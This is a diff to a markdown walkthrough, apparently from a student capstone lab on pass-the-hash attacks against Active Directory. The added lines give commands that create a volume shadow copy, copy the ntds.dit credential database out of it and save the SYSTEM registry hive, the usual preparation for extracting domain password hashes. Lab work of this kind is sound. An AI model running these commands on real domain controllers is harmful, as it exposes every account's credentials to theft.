@@ -22,3 +22,16 @@ Back onto your Server, we will now want to install DSInternal suite of PSModules
 
 After this is done, reboot the server.
 
+After the server is rebooted, log back in with domain admin account. We will now need to copy AD's database files through a shadow volume
+
+Open up a cmd admin window and run these commands to do so:
+
+`mkdir c:\extract`
+
+`vssadmin create shadow /for=c:`
+
+`copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\windows\ntds\ntds.dit c:\Extract\ntds.dit`
+
+`reg SAVE HKLM\SYSTEM c:\Extract\sys`
+
+![](https://github.com/richnadeau/Capstone/blob/main/PTH/Screenshots/ShadowADDB.png?raw=true)
